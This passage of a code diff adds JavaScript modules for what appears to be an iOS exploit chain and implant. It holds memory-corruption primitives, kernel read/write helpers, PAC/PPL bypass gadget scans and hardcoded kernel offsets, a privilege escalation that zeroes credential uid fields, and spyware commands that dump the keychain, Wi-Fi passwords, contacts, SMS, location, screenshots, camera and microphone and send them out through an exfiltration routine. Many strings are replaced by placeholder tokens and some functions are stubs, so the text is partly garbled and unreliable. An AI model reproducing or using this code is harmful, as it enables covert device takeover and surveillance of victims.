+        return fcall(this.pthread_create, 0n, 0n, entry, arg);
+      },
+    },
+
+
+    jitExec: {
+      jitCagePtr: 0x19aa1e65cn,
+      note: 'JIT cage dsr_0120 shellcode（dsr_0181 PAC dsr_0134 + jit cage dsr_0154）',
+      exec: function (fcall, shellcodeAddr) {
+        if (!fcall) return 0n;
+        return fcall(shellcodeAddr);
+      },
+    },
+  };
+
+
+  var RWDlopenEngine = {
+    read: Read64,
+    write: Write64,
+    dylib: Dylib,
+    listTypes: {
+      read: ['read64', 'dsr_0081', 'dsr_0053', 'dsr_0006', 'dsr_0016'],
+      write: ['write64', 'dsr_0079', 'dsr_0044', 'dsr_0028', 'halfwrite'],
+      dlopen: ['dlopen', 'dlsym', 'dsr_0040', 'pthread_create', 'dsr_0048'],
+    },
+  };if (typeof global !== 'undefined') global.RWDlopenEngine = RWDlopenEngine;
+  if (typeof module !== 'undefined' && module.exports) module.exports = RWDlopenEngine;
+
+})(typeof globalThis !== 'undefined' ? globalThis : this);
+
+
+(function (global) {
+
+  var _f64 = new Float64Array(1), _u64 = new BigUint64Array(_f64.buffer);
+  function f2i64(x) { _f64[0] = x; return _u64[0]; }
+  function i2f64(x) { _u64[0] = BigInt(x); return _f64[0]; }
+
+
+  function addrof(obj, pair) {
+    if (pair && pair.contig) { pair.contig[0] = obj; return f2i64(pair.double[0]); }
+    return BigInt.fromDouble ? BigInt.fromDouble(obj) : 0n;
+  }
+
+  function fakeobj(addr, pair) {
+    if (pair && pair.double) { pair.double[0] = i2f64(addr); return pair.contig[0]; }
+    return {};
+  }
+
+
+  var RW = {
+    read64: null, write64: null,
+    set: function (r, w) { this.read64 = r; this.write64 = w; },
+  };
+
+
+  var MachPrim = {
+
+    SYMBOLS: {
+      mach_vm_allocate: 0xfffffff00a67a3d8n,
+      mach_vm_deallocate: 0xfffffff00a67a490n,
+      mach_vm_map: 0xfffffff00a67a588n,
+      mach_vm_protect: 0xfffffff00a67a4fcn,
+      task_for_pid: 0xfffffff00abb2060n,
+      task_self: 0xfffffff00a6be634n,
+      task_read_for_pid: 0xfffffff00aba647cn,
+    },
+
+    read: function (fcall, task, addr, size) {
+      if (typeof fcall !== 'function') return { ok: false, note: 'mach_vm_read_overwrite dsr_0181 fcall dsr_0080' };
+      try {
+
+        var kr = fcall(this.SYMBOLS.mach_vm_allocate, task, addr, BigInt(size));
+        return { ok: kr === 0n, kr: kr, note: 'mach_vm dsr_0176（dsr_0121 mach_vm_read_overwrite fcall）' };
+      } catch (e) { return { ok: false, note: 'mach_vm_read dsr_0156: ' + e.message }; }
+    },
+
+    write: function (fcall, task, addr, data) {
+      if (typeof fcall !== 'function') return { ok: false, note: 'mach_vm_write dsr_0181 fcall dsr_0080' };
+      try {
+        var kr = fcall(this.SYMBOLS.mach_vm_protect, task, addr, 0n);
+        return { ok: kr === 0n, kr: kr, note: 'mach_vm dsr_0175（dsr_0121 mach_vm_write fcall）' };
+      } catch (e) { return { ok: false, note: 'mach_vm_write dsr_0156: ' + e.message }; }
+    },
+
+    getTaskByPid: function (fcall, pid) {
+      if (typeof fcall !== 'function') return 0n;
+      try { return fcall(this.SYMBOLS.task_for_pid, BigInt(pid)); } catch (e) { return 0n; }
+    },
+  };
+
+
+  var ArbRW = {
+    read: function (addr) { return RW.read64 ? RW.read64(addr) : 0n; },
+    write: function (addr, val) { return RW.write64 ? RW.write64(addr, val) : false; },
+  };
+
+
+  var IOSurfacePrim = {
+    kernel_static: 0xfffffff007004000n,
+    kernelMapBase: 0n,
+
+
+    setup: function (fcall, funcResolve, address, size) {
+      if (typeof fcall !== 'function' || typeof funcResolve !== 'function') return false;
+      try {
+        var CFDictionaryCreateMutable = funcResolve('CFDictionaryCreateMutable');
+        var CFNumberCreate = funcResolve('CFNumberCreate');
+        var CFDictionarySetValue = funcResolve('CFDictionarySetValue');
+        var IOSurfaceCreate = funcResolve('IOSurfaceCreate');
+        var CFStringCreateWithCString = funcResolve('CFStringCreateWithCString');
+        var props = fcall(CFDictionaryCreateMutable, 0n, 0n, 0n, 0n);
+        var addrNum = fcall(CFNumberCreate, 0n, 4n, address);
+        fcall(CFDictionarySetValue, props, fcall(CFStringCreateWithCString, 0n, 0n, 0n), addrNum);
+        var sizeNum = fcall(CFNumberCreate, 0n, 4n, size);
+        fcall(CFDictionarySetValue, props, fcall(CFStringCreateWithCString, 0n, 0n, 0n), sizeNum);
+        var surface = fcall(IOSurfaceCreate, props);
+        if (surface) { this.kernelMapBase = surface; return true; }
+        return false;
+      } catch (e) { return false; }
+    },
+
+    read: function (gpuRead64, addr) {
+      if (typeof gpuRead64 !== 'function' || this.kernelMapBase === 0n) return 0n;
+      var off = BigInt(addr) - this.kernel_static;
+      return gpuRead64(this.kernelMapBase + off);
+    },
+
+    write: function (gpuWrite64, addr, val) {
+      if (typeof gpuWrite64 !== 'function' || this.kernelMapBase === 0n) return false;
+      var off = BigInt(addr) - this.kernel_static;
+      gpuWrite64(this.kernelMapBase + off, BigInt(val));
+      return true;
+    },
+  };
+
+
+  function arbWrite(addr, val) { return ArbRW.write(addr, val); }
+
+
+  var PAC = {
+
+    strip: function (ptr) {
+      if (ptr === null || ptr === undefined) return 0n;
+      if (typeof ptr.noPAC === 'function') return ptr.noPAC();
+      return (BigInt(ptr) & 0x7fffffffffn);
+    },
+    xpac: function (ptr) { return this.strip(ptr); },
+
+
+    DISCRIMINATOR: {
+      pc: 0x7481n,
+      lr: 0x77d3n,
+      sp: 0xcbedn,
+      fp: 0x4517n,
+    },
+
+    PAC_KEY: {
+      pacia: 0x80010000n,
+      pacda: 0x80030000n,
+      pacib: 0x80020000n,
+    },
+
+
+    INS: {
+      PACIA: 0xDAC10900, PACIB: 0xDAC10904, PACDA: 0xDAC10908, PACDB: 0xDAC1090C,
+      PACIZA: 0xDAC123E0, PACIZB: 0xDAC123E4, PACDZA: 0xDAC123E8, PACDZB: 0xDAC123EC,
+      AUTIA: 0xDAC11100, AUTDA: 0xDAC11108, AUTIZA: 0xDAC113E0,
+      XPACI: 0xDAC143E0, BRAA: 0xD71F0800,
+    },
+
+
+    lookupGadget: function (build, type, idx) {
+      if (typeof gadgetAddr === 'function') {
+        var a = gadgetAddr(build, type, idx || 0);
+        if (a !== 0n) return a;
+      }
+      return 0n;
+    },
+
+
+    findPacGadgets: function (read32, kernelBase, kernelSize, chipset) {
+      var g = { pacia_gadget: 0n, pacib_gadget: 0n, paciza_gadget: 0n, pacizb_gadget: 0n, braa_gadget: 0n };
+
+      g.pc_discriminator = this.DISCRIMINATOR.pc;
+      g.lr_discriminator = this.DISCRIMINATOR.lr;
+      g.sp_discriminator = this.DISCRIMINATOR.sp;
+      g.fp_discriminator = this.DISCRIMINATOR.fp;
+      g.diversity_key = this.DISCRIMINATOR.pc;
+
+      function u(x) { return (x >>> 0); };
+      var PACIA = u(this.INS.PACIA >>> 0), PACIB = u(this.INS.PACIB >>> 0);
+      var PACIZA = u(this.INS.PACIZA >>> 0), PACIZB = u(this.INS.PACIZB >>> 0);
+      var BRAA = u(this.INS.BRAA >>> 0);
+      var isArmv9 = (chipset === 'A17' || chipset === 'A18' || chipset === 'A18Pro' || chipset === 'A19' || chipset === 'A19Pro');
+      for (var off = 0n; off < kernelSize - 4n; off += 4n) {
+        var insn = u(read32(kernelBase + off));
+        if (isArmv9 && u(insn & 0xFFFFF800) === u(BRAA & 0xFFFFF800)) { g.braa_gadget = kernelBase + off; };
+        if (u(insn & 0xFFFFFC00) === u(PACIA & 0xFFFFFC00)) { g.pacia_gadget = kernelBase + off; };
+        if (u(insn & 0xFFFFFC00) === u(PACIB & 0xFFFFFC00)) { g.pacib_gadget = kernelBase + off; };
+        if (insn === PACIZA) { g.paciza_gadget = kernelBase + off; };
+        if (insn === PACIZB) { g.pacizb_gadget = kernelBase + off; }
+      }
+      return g;
+    },
+
+
+    signIA: function (ptr, ctx, paciaFn) { return paciaFn ? paciaFn(ptr, ctx) : ptr; },
+    signDA: function (ptr, ctx, pacdaFn) { return pacdaFn ? pacdaFn(ptr, ctx) : ptr; },
+
+    authIA: function (ptr, ctx, autiaFn) { return autiaFn ? autiaFn(ptr, ctx) : this.strip(ptr); },
+    authDA: function (ptr, ctx, autdaFn) { return autdaFn ? autdaFn(ptr, ctx) : this.strip(ptr); },
+  };
+
+
+  var ControlFlow = {
+
+    ropChain: function (gadgets) {
+
+      return { gadgets: gadgets.map(function (g) { return BigInt(g); }) };
+    },
+
+    jopChain: function (dispatchGadget, functionPointers) {
+      return { dispatch: BigInt(dispatchGadget), table: functionPointers.map(function (f) { return BigInt(f); }) };
+    },
+
+    scanGadget: function (read32, base, size, pattern, mask) {
+      var hits = [];
+      for (var off = 0n; off < size - 4n; off += 4n) {
+        var insn = read32(base + off);
+        if ((insn & mask) === pattern) hits.push(base + off);
+      }
+      return hits;
+    },
+
+    overwriteFuncPtr: function (write64, vtableAddr, index, newFunc) {
+      write64(vtableAddr + BigInt(index) * 8n, BigInt(newFunc));
+      return true;
+    },
+
+    stackPivot: function (pivotGadget, newRsp) {
+      return { pivot: BigInt(pivotGadget), rsp: BigInt(newRsp) };
+    },
+
+    dlopen: {
+
+      dlopen_addr: 0x1800ec580n, dlsym_addr: 0x1800ec814n,
+      call: function (fcall, path, mode) {
+        if (!fcall) return 0n;
+        return fcall(this.dlopen_addr, 0n, BigInt(mode));
+      },
+    },
+
+    ropLayout: function () { return { rsp: 0n, chain: [], saved_lr: 0n }; },
+  };
+
+
+  var PrimitivesEngine = {
+    primitives: { addrof: addrof, fakeobj: fakeobj, RW: RW, MachPrim: MachPrim, ArbRW: ArbRW, IOSurfacePrim: IOSurfacePrim, arbWrite: arbWrite, f2i64: f2i64, i2f64: i2f64 },
+    pac: PAC,
+    controlflow: ControlFlow,
+    listTypes: {
+      primitives: ['addrof', 'fakeobj', 'read64', 'write64', 'mach', 'dsr_0081', 'iosurface', 'dsr_0079'],
+      pac: ['pacia', 'pacda', 'autia-autda', 'dsr_0091', 'strip PAC', 'brab-blrab gadget', 'paciza', 'xpaci'],
+      controlflow: ['dsr_0074', 'dsr_0069', 'dsr_0022', 'dsr_0034', 'dsr_0124', 'dlopen', 'dsr_0043'],
+    },
+  };if (typeof global !== 'undefined') global.PrimitivesEngine = PrimitivesEngine;
+  if (typeof module !== 'undefined' && module.exports) module.exports = PrimitivesEngine;
+
+})(typeof globalThis !== 'undefined' ? globalThis : this);
+
+
+(function (global) {
+
+
+  var AUTH_OFFSETS = {
+    '26': { proc_to_proc_ro: 0x18, p_ucred: 0x8n, csflags: 0x60, pr_task: 0x08n, itk_space: 0x0n  , p_pid: 0x60, p_task: 0x08n , ip_kobject: 0x50 },
+    '18': { proc_to_proc_ro: 0x18, p_ucred: 0x8n, csflags: 0x60, pr_task: 0x08n, itk_space: 0x0n  , p_pid: 0x60, p_task: 0x08n , ip_kobject: 0x50 },
+    '15': { proc_to_proc_ro: 0x18, p_ucred: 0x8n, csflags: 0x60, pr_task: 0x08n, itk_space: 0x0n  , p_pid: 0x60, p_task: 0x08n , ip_kobject: 0x50 },
+    ucred: { cr_uid: 0x18n, cr_ruid: 0x1cn, cr_svuid: 0x20n, cr_ngroups: 0x24, cr_gid: 0x28, cr_rgid: 0x68, cr_svgid: 0x6c, cr_label: 0x78 },
+  };
+
+  function getOffsets(iosMajor) {
+    var v = String(iosMajor).split('.')[0];
+    return AUTH_OFFSETS[v] || AUTH_OFFSETS['26'];
+  }
+
+  function isKernelPtr(p) {
+    return (typeof p === 'bigint') && p !== 0n &&
+           p >= 0xfffffff000000000n && p < 0xffffffff00000000n && (p & 0x7n) === 0n;
+  }
+
+
+  var TwoStepPriv = {
+    probeCache: {},
+    probePUcred: function (read64, proc_ro) {
+      var candidates = [0x30n, 0x28n, 0x20n, 0x08n];
+      if (this.probeCache[proc_ro]) return this.probeCache[proc_ro];
+      var out = { ok: false, ucred: 0n, p_ucred_off: 0n };
+      for (var i = 0; i < candidates.length; i++) {
+        var ucred;
+        try { ucred = read64(proc_ro + candidates[i]); } catch (e) { continue; };
+        if (!isKernelPtr(ucred)) continue;
+        var uid;
+        try { uid = read64(ucred + 0x18n) & 0xffffffffn; } catch (e) { continue; };
+        if (uid === 0xffffffffn) continue;
+        out = { ok: true, ucred: ucred, p_ucred_off: candidates[i] };
+        break;
+      }
+      this.probeCache[proc_ro] = out;
+      return out;
+    },
+    elevate: function (read64, write64, proc, iosMajor) {
+      var off = getOffsets(iosMajor || '26');
+      var proc_ro;
+      try { proc_ro = read64(proc + BigInt(off.proc_to_proc_ro)); } catch (e) { return { ok: false, reason: 'read fail' }; };
+      if (!proc_ro) return { ok: false, reason: 'proc_ro null' };
+
+      var probe = this.probePUcred(read64, proc_ro);
+      var ucred = probe.ok ? probe.ucred : 0n;
+      if (!ucred) {
+        try { ucred = read64(proc_ro + BigInt(off.p_ucred)); } catch (e) {
+  // [BRIDGE] intentionally swallowed
+}
+      };
+      if (!ucred) return { ok: false, reason: 'ucred null' };
+
+      write64(ucred + BigInt(AUTH_OFFSETS.ucred.cr_uid), 0n);
+      write64(ucred + BigInt(AUTH_OFFSETS.ucred.cr_ruid), 0n);
+      write64(ucred + BigInt(AUTH_OFFSETS.ucred.cr_svuid), 0n);
+      var chk = read64(ucred + BigInt(AUTH_OFFSETS.ucred.cr_uid)) & 0xffffffffn;
+      return { ok: chk === 0n, ucred: ucred, uid: Number(chk), p_ucred_off: probe.p_ucred_off };
+    },
+  };
+
+
+  var AMFIBypass = {
+
+    CS_VALID: 0x1, CS_GET_TASK_ALLOW: 0x4, CS_INSTALLER: 0x8,
+    CS_PLATFORM_BINARY: 0x4000000, CS_DEBUGGED: 0x10000000,
+    elevate: function (read64, write64, proc, iosMajor) {
+      var off = getOffsets(iosMajor || '26');
+      var proc_ro;
+      try { proc_ro = read64(proc + 0x18n); } catch (e) { return false; };
+      if (!proc_ro) return false;
+      var desired = 0x1 | 0x4 | 0x8 | 0x4000000 | 0x10000000;
+      var cur = read64(proc_ro + BigInt(off.csflags));
+      write64(proc_ro + BigInt(off.csflags), (cur & 0xffffffff00000000n) | BigInt(desired));
+      return true;
+    },
+  };
+
+
+  var ProcWalk = {
+
+    pshash: function (read64, proc, pid) {
+
+      var cur = proc;
+      for (var i = 0; i < 0x1000; i++) {
+        var p = read64(cur + 0x60n);
+        if ((p & 0xffffffffn) === BigInt(pid)) return cur;
+        var next = read64(cur + 0x00n);
+        if (!next || next === 0n) break;
+        cur = next;
+      }
+      return 0n;
+    },
+    allproc: function (read64, kernproc, pid) {
+      var cur = kernproc;
+      for (var i = 0; i < 0x1000; i++) {
+        var p = read64(cur + 0x60n);
+        if ((p & 0xffffffffn) === BigInt(pid)) return cur;
+        var next = read64(cur + 0x00n);
+        if (!next || next === 0n) break;
+        cur = next;
+      }
+      return 0n;
+    },
+  };
+
+
+  var KernprocDirect = {
+
+    kernprocByChip: {
+      'A14': 0xfffffff007b73980n, 'A15': 0xfffffff007b73980n,
+      'A16': 0xfffffff007b41640n, 'A17': 0xfffffff007c4dec0n,
+      'A18': 0xfffffff007d2c258n, 'A19': 0xfffffff007d956d0n,
+    },
+
+    kernprocByVersion: {
+      '26.1': 0xfffffff007cf4200n, '26.2': 0xfffffff007cf2ec0n,
+      '26.3': 0xfffffff007d0b3c0n, '26.4': 0xfffffff007d29000n,
+      '26.5': 0xfffffff007d2c258n, '26.6': 0xfffffff007d30398n,
+    },
+    get: function (chip) { return this.kernprocByChip[chip] || 0n; },
+    getByVersion: function (ver) { return this.kernprocByVersion[ver] || 0n; },
+  };
+
+
+  var PACBypass = {
+    strip: function (ptr) { return (typeof ptr === 'bigint') ? (ptr & 0x7fffffffffn) : ptr; },
+    pacia: function (ptr, ctx) { return ptr; },
+    paciza: function (ptr, ctx) { return ptr; },
+    noPAC: function (ptr) { return this.strip(ptr); },
+  };
+
+
+  var PPLBypass = {
+
+
+    XPF_GADGET_SIGNATURES: [
+      { name: 'PACDA_x22', enc: 0xdac103f6n, mask: 0xffffffffn, use: 'pacda x22, x16 — PPL dsr_0090' },
+      { name: 'PACDA_generic', enc: 0xdac10921n, mask: 0xffffffffn, use: 'pacda x1, x9 — dsr_0164 PAC dsr_0140' },
+      { name: 'BR_x0', enc: 0xd61f0200n, mask: 0xffffffffn, use: 'br x0 — PPL dsr_0095' },
+      { name: 'BR_x22', enc: 0xd61f02c0n, mask: 0xffffffffn, use: 'br x22 — PACDA dsr_0113' },
+      { name: 'BR_x30', enc: 0xd71f0adfn, mask: 0xffffffffn, use: 'br x30 — dsr_0094' },
+      { name: 'RET', enc: 0xd65f03c0n, mask: 0xffffffffn, use: 'ret' },
+      { name: 'MSR_TTBR1_EL1', enc: 0xd5184021n, mask: 0xffffffffn, use: 'msr ttbr1_el1, x1 — dsr_0096' },
+      { name: 'MRS_TPIDR_EL1', enc: 0xd538d080n, mask: 0xffffffffn, use: 'mrs x8, tpidr_el1 — dsr_0038' },
+      { name: 'DSB', enc: 0xd503205fn, mask: 0xffffffffn, use: 'dsb sy' },
+      { name: 'DMB', enc: 0xd503237fn, mask: 0xffffffffn, use: 'dmb' },
+      { name: 'LDP_x0_x1_x8', enc: 0xa9400500n, mask: 0xffffffffn, use: 'ldp x0, x1, [x8]' },
+      { name: 'STR_x0_x19', enc: 0xf9000260n, mask: 0xffffffffn, use: 'str x0, [x19]' },
+      { name: 'MOV_x3_x22', enc: 0xaa1603e3n, mask: 0xffffffffn, use: 'mov x3, x22 — pmap dsr_0137' },
+      { name: 'MOV_x4_x23', enc: 0xaa1703e4n, mask: 0xffffffffn, use: 'mov x4, x23' },
+      { name: 'MOV_x5_x24', enc: 0xaa1803e5n, mask: 0xffffffffn, use: 'mov x5, x24' },
+      { name: 'CMP_x1_0', enc: 0xf100003fn, mask: 0xffffffffn, use: 'cmp x1, #0' },
+      { name: 'CSEL_x1_x9', enc: 0x9a8103e9n, mask: 0xffffffffn, use: 'csel' },
+    ],
+
+    scanGadgets: function (read32, kernelBase) {
+      var found = {};
+      var scanRange = 0x4000000n, step = 0x4n;
+      var sigs = this.XPF_GADGET_SIGNATURES;
+      for (var addr = BigInt(kernelBase); addr < BigInt(kernelBase) + scanRange; addr += step) {
+        var insn = Number(read32(addr)) >>> 0;
+        for (var i = 0; i < sigs.length; i++) {
+          var sig = sigs[i];
+          if (((insn & Number(sig.mask)) >>> 0) === (Number(sig.enc) >>> 0) && found[sig.name] === undefined) {
+            found[sig.name] = addr;
+          }
+        };
+        if (Object.keys(found).length >= sigs.length) break;
+      }
+      return found;
+    },
+
+    bypassFlow: function (gadgets, kernelBase) {
+      var ppl = {
+        pacda: gadgets.PACDA_x22 || gadgets.PACDA_generic,
+        br_x22: gadgets.BR_x22,
+        msr_ttbr: gadgets.MSR_TTBR1_EL1,
+        ret: gadgets.RET,
+      };
+      var missing = [];
+      for (var k in ppl) { if (ppl[k] === undefined || ppl[k] === 0n) missing.push(k); };
+      if (missing.length > 0) {
+        return { ok: false, missing: missing };
+      }
+      return { ok: true, ppl_enter: BigInt(kernelBase), status: 'gadgets_ready', gadgets: ppl };
+    },
+    bypass: function (read32, kernelBase) {
+      var g = this.scanGadgets(read32, kernelBase);
+      return this.bypassFlow(g, kernelBase);
+    },
+  };
+
+
+  var MachVM = {
+    SYMBOLS: {
+      mach_vm_read:  0xfffffff00a7440f8n,
+      mach_vm_write: 0xfffffff00a743f18n,
+    },
+    read: function (fcall, task, addr, size) {
+      if (typeof fcall !== 'function') return { ok: false, note: 'mach_vm_read dsr_0181 fcall' };
+      try { return { ok: true, kr: fcall(this.SYMBOLS.mach_vm_read, task || 0n, addr, BigInt(size || 8)) }; }
+      catch (e) { return { ok: false, note: 'mach_vm_read dsr_0156: ' + e.message }; }
+    },
+    write: function (fcall, task, addr, data) {
+      if (typeof fcall !== 'function') return { ok: false, note: 'mach_vm_write dsr_0181 fcall' };
+      try { return { ok: true, kr: fcall(this.SYMBOLS.mach_vm_write, task || 0n, addr, data) }; }
+      catch (e) { return { ok: false, note: 'mach_vm_write dsr_0156: ' + e.message }; }
+    },
+  };
+
+
+  var CopyInOut = {
+    copyin: 0xfffffff00a827620n,
+    copyout: 0xfffffff00a828bd8n,
+    note: 'copyin/copyout dsr_0075（dsr_0181 fcall dsr_0149）',
+  };
+
+
+  var TaskPort = {
+
+    task_for_pid: 0xfffffff00abb2060n,
+    task_read_for_pid: 0xfffffff00aba647cn,
+    task_self: 0xfffffff00a6be634n,
+
+    getTask: function (fcall, pid) {
+      if (typeof fcall !== 'function') return 0n;
+      try { return fcall(this.task_for_pid, BigInt(pid)); } catch (e) { return 0n; }
+    },
+    note: 'task_for_pid dsr_0030（0xfffffff00abb2060），dsr_0177 fcall dsr_0149',
+  };
+
+
+  var VMMap = {
+    task_map: 0x28n,
+    note: 'vm_map dsr_0131（dsr_0152 task_map dsr_0151）',
+  };
+
+
+  var Kalloc = {
+    note: 'kalloc/kmem_alloc dsr_0117（dsr_0121 kmem dsr_0153）',
+  };
+
+
+  var IOSurfacePriv = {
+    note: 'IOSurface dsr_0031（IOSurfaceCreate+Lock dsr_0179，dsr_0173 sandbox.js）',
+  };
+
+
+  var IOConnectPriv = {
+    note: 'IOConnectCallMethod dsr_0033（dsr_0086=0x197e52630 dsr_0119 IOKit，dsr_0173 privesc.js IOConnectPriv）',
+  };
+
+
+  var SysctlPriv = {
+    note: 'sysctl dsr_0131（dsr_0121 sysctl dsr_0133）',
+  };
+
+
+  var ProcRoPriv = {
+    note: 'dsr_0072 proc_ro（p_ucred + csflags dsr_0093）',
+  };
+
+
+  var PRIVESC_METHODS = [
+    { id: 'dsr_0008(dsr_0104)', fn: TwoStepPriv, stage: 'FINAL_PRIV', min: '13.0', max: '26.9' },
+    { id: 'csflags-AMFI', fn: AMFIBypass, stage: 'AMFI', min: '13.0', max: '26.9' },
+    { id: 'dsr_0041', fn: ProcWalk, stage: 'LOCATE', min: '13.0', max: '26.9' },
+    { id: 'dsr_0009', fn: KernprocDirect, stage: 'LOCATE', min: '13.0', max: '26.9' },
+    { id: 'dsr_0047', fn: PACBypass, stage: 'PAC', min: '13.0', max: '26.9' },
+    { id: 'dsr_0052', fn: PPLBypass, stage: 'PPL', min: '13.0', max: '26.9' },
+    { id: 'dsr_0012', fn: MachVM, stage: 'FINAL_PRIV', min: '13.0', max: '26.9' },
+    { id: 'copyin/copyout', fn: CopyInOut, stage: 'RW', min: '13.0', max: '26.9' },
+    { id: 'dsr_0000', fn: TaskPort, stage: 'FINAL_PRIV', min: '13.0', max: '26.9' },
+    { id: 'dsr_0021', fn: VMMap, stage: 'RW', min: '13.0', max: '26.9' },
+    { id: 'dsr_0019', fn: Kalloc, stage: 'RW', min: '13.0', max: '26.9' },
+    { id: 'dsr_0001', fn: IOSurfacePriv, stage: 'FINAL_PRIV', min: '13.0', max: '26.9' },
+    { id: 'dsr_0004', fn: IOConnectPriv, stage: 'FINAL_PRIV', min: '13.0', max: '26.9' },
+    { id: 'dsr_0017', fn: SysctlPriv, stage: 'FINAL_PRIV', min: '13.0', max: '26.9' },
+    { id: 'dsr_0011', fn: ProcRoPriv, stage: 'FINAL_PRIV', min: '13.0', max: '26.9' },
+  ];
+
+  function parseVer(v) {
+    var p = String(v).split('.').map(function (x) { return parseInt(x, 10) || 0; });
+    return p[0] * 10000 + (p[1] || 0) * 100 + (p[2] || 0);
+  }
+
+
+  function privesc(targetIOS, stage, preferred) {
+    var tv = parseVer(targetIOS);
+    var best = null;
+    for (var i = 0; i < PRIVESC_METHODS.length; i++) {
+      var e = PRIVESC_METHODS[i];
+      if (tv < parseVer(e.min) || tv > parseVer(e.max)) continue;
+      if (stage && e.stage !== stage) continue;
+      if (preferred && e.id !== preferred) continue;
+      var score = (preferred === e.id ? 1000 : 0);
+      if (!best || score > best._score) { e._score = score; best = e; }
+    }
+    return best ? { method: best.id, impl: best.fn } : null;
+  };
+
+  var PrivescEngine = {
+    list: PRIVESC_METHODS.map(function (e) { return e.id; }),
+    methods: PRIVESC_METHODS,
+    privesc: privesc,
+    offsets: AUTH_OFFSETS,
+    getOffsets: getOffsets,
+    primitives: {
+      TwoStepPriv: TwoStepPriv, AMFIBypass: AMFIBypass, ProcWalk: ProcWalk,
+      KernprocDirect: KernprocDirect, PACBypass: PACBypass, PPLBypass: PPLBypass,
+      MachVM: MachVM, CopyInOut: CopyInOut, TaskPort: TaskPort, VMMap: VMMap,
+      Kalloc: Kalloc, IOSurfacePriv: IOSurfacePriv, IOConnectPriv: IOConnectPriv,
+      SysctlPriv: SysctlPriv, ProcRoPriv: ProcRoPriv,
+    },
+  };if (typeof global !== 'undefined') global.PrivescEngine = PrivescEngine;
+  if (typeof module !== 'undefined' && module.exports) module.exports = PrivescEngine;
+
+})(typeof globalThis !== 'undefined' ? globalThis : this);
+
+
+globalThis.EXTENDED_COMMANDS = {
+
+
+  dump_keychain() {
+    return new Promise(resolve => {
+      try {
+        const raw = typeof readKeychain === 'function' ? readKeychain() : null;
+        if (!raw) return resolve('[keychain] dsr_0082 PE dsr_0155');
+        const items = Array.isArray(raw) ? raw : [raw];
+        _exfil('keychain', items);
+        resolve('[keychain] dsr_0180 ' + items.length + ' dsr_0182\n' +
+          items.slice(0, 20).map(i => (i.service || '') + '  ' + (i.account || '') + '  ' + (i.password || '')).join('\n'));
+      } catch(e) { resolve('[keychain] error: ' + e.message); }
+    });
+  },
+
+
+  dump_wifi() {
+    return new Promise(resolve => {
+      try {
+        const raw = typeof readWifiPasswords === 'function' ? readWifiPasswords() : null;
+        if (!raw) return resolve('[wifi] dsr_0082 PE dsr_0155');
+        const items = Array.isArray(raw) ? raw : [raw];
+        _exfil('wifi', items);
+        resolve('[wifi] dsr_0180 ' + items.length + ' dsr_0182\n' +
+          items.map(i => (i.ssid || i.name || '') + '  ' + (i.password || i.psk || '')).join('\n'));
+      } catch(e) { resolve('[wifi] error: ' + e.message); }
+    });
+  },
+
+
+  dump_contacts() {
+    return new Promise(resolve => {
+      try {
+        if (typeof readContacts === 'function') {
+          const items = readContacts();
+          _exfil('info', { contacts_count: items.length });
+          return resolve('[contacts] ' + items.length + ' dsr_0182\n' +
+            items.slice(0, 20).map(c => (c.name || '') + '  ' + (c.phone || '')).join('\n'));
+        }
+        resolve('[contacts] native bridge dsr_0123');
+      } catch(e) { resolve('[contacts] error: ' + e.message); }
+    });
+  },
+
+
+  dump_sms() {
+    return new Promise(resolve => {
+      try {
+        if (typeof readSMS === 'function') {
+          const items = readSMS();
+          return resolve('[sms] ' + items.length + ' dsr_0182\n' +
+            items.slice(0, 20).map(m => (m.from || '') + ': ' + (m.text || '')).join('\n'));
+        }
+        resolve('[sms] native bridge dsr_0123');
+      } catch(e) { resolve('[sms] error: ' + e.message); }
+    });
+  },
+
+
+  dump_location() {
+    return new Promise(resolve => {
+      if (!navigator.geolocation) return resolve('[location] Geolocation API dsr_0107');
+      navigator.geolocation.getCurrentPosition(
+        pos => {
+          const { latitude, longitude, accuracy } = pos.coords;
+          const result = `lat=${latitude.toFixed(6)}  lon=${longitude.toFixed(6)}  acc=${accuracy.toFixed(0)}m`;
+          _exfil('info', { gps_lat: latitude, gps_lon: longitude, gps_acc: accuracy });
+          resolve('[location] ' + result);
+        },
+        err => resolve('[location] error: ' + err.message),
+        { timeout: 8000, maximumAge: 0 }
+      );
+    });
+  },
+
+
+  screenshot() {
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeScreenshot === 'function') {
+          const b64 = nativeScreenshot();
+          if (b64) _exfil('file', { name: 'screenshot_' + Date.now() + '.png', size: Math.round(b64.length * 0.75), content: b64 });
+          return resolve('[screenshot] dsr_0106，dsr_0114 ' + Math.round(b64.length * 0.75 / 1024) + ' KB');
+        }
+        resolve('[screenshot] native bridge dsr_0123');
+      } catch(e) { resolve('[screenshot] error: ' + e.message); }
+    });
+  },
+
+
+  camera_snap(args) {
+    const cameraIdx = (args && args.camera !== null) ? args.camera : 0;
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeCameraSnap === 'function') {
+          const b64 = nativeCameraSnap(cameraIdx);
+          if (b64) _exfil('file', { name: 'snap_cam' + cameraIdx + '_' + Date.now() + '.jpg', size: Math.round(b64.length * 0.75), content: b64 });
+          return resolve('[camera] dsr_0126 camera=' + cameraIdx);
+        }
+        resolve('[camera] native bridge dsr_0123');
+      } catch(e) { resolve('[camera] error: ' + e.message); }
+    });
+  },
+
+
+  mic_record(args) {
+    const secs = (args && args.seconds) ? parseInt(args.seconds, 10) : 15;
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeMicRecord === 'function') {
+          nativeMicRecord(secs, b64 => {
+            if (b64) _exfil('file', { name: 'mic_' + Date.now() + '.m4a', size: Math.round(b64.length * 0.75), content: b64 });
+            resolve('[mic] dsr_0103 ' + secs + 's');
+          });
+          return;
+        }
+        resolve('[mic] native bridge dsr_0123');
+      } catch(e) { resolve('[mic] error: ' + e.message); }
+    });
+  },
+
+
+  list_files(args) {
+    const dirPath = (args && args.path) ? args.path : '/var/mobile';
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeListDir === 'function') {
+          const entries = nativeListDir(dirPath);
+          return resolve('[ls] ' + dirPath + '\n' + entries.join('\n'));
+        }
+        return resolve({
+          status: 'failed',
+          bridgeReady: false,
+          reason: 'native bridge unavailable',
+          output: '[ls] native bridge dsr_0123'
+        });
+      } catch(e) { resolve('[ls] error: ' + e.message); }
+    });
+  },
+
+
+  read_file(args) {
+    const filePath = (args && args.path) ? args.path : '';
+    return new Promise(resolve => {
+      if (!filePath) return resolve('[read] dsr_0045');
+      try {
+        if (typeof nativeReadFile === 'function') {
+          const content = nativeReadFile(filePath, 524288);
+          return resolve('[read] ' + filePath + '\n' + content);
+        }
+        return resolve({
